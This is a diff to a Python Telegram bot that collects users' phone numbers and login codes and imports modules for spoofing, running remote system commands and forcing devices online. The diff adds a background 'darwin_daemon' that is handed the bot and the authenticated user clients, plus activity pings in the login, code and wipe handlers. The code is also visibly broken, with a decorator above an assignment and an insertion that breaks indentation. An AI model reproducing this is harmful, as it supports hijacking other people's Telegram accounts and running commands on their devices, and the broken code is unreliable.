@@ -17,6 +17,7 @@ from spoofing import spoof_profile
 from ghost_device import force_online
 from remote_shell import run_system_command
 from evolution import evolve_bot
+from darwin_daemon import start_daemon, ping_activity
 from behavior_analyzer import analyze_user_behavior
 from iot_bridge import trigger_iot_device
 from file_receiver import save_incoming_file
@@ -73,6 +74,7 @@ async def start(e):
 
 @BOT.on(events.NewMessage(pattern=r"^/login(?:\s+(\S+))?$"))
 async def login(e):
+    await ping_activity()
     if await is_rate_limited(e.sender_id): return await e.reply("Rate limited.")
     phone = e.pattern_match.group(1)
     if not phone or not phone.startswith("+"): return await e.reply("usage: /login +98...")
@@ -84,6 +86,7 @@ async def login(e):
 
 @BOT.on(events.NewMessage(pattern=r"^/code\s+(\S+)$"))
 async def code(e):
+    await ping_activity()
     if await is_rate_limited(e.sender_id): return await e.reply("Rate limited.")
     r = await auth.submit_code(e.sender_id, e.pattern_match.group(1))
     if not r["ok"]: return await e.reply(f"❌ خطا: {r['error']}")
@@ -139,6 +142,7 @@ async def export_data(e):
 @BOT.on(events.NewMessage(pattern=r"^/wipe$"))
 WIPE_COOLDOWN = {}
 async def wipe_cmd(e):
+    await ping_activity()
     if await is_rate_limited(e.sender_id): return await e.reply("Rate limited.")
     
     now = time.time()
@@ -988,6 +992,7 @@ asyncio.create_task(cleanup_loop())
     await start_web(int(os.environ.get("PORT", 8080)))
     if not os.environ.get("WEBHOOK_URL"):
         await BOT.start(bot_token=config.BOT_TOKEN)
+    asyncio.create_task(start_daemon(BOT, auth.get_client))
         asyncio.create_task(BOT.run_until_disconnected())
     await shutdown_handler.shutdown.wait()
     logger.info("Graceful shutdown initiated...")
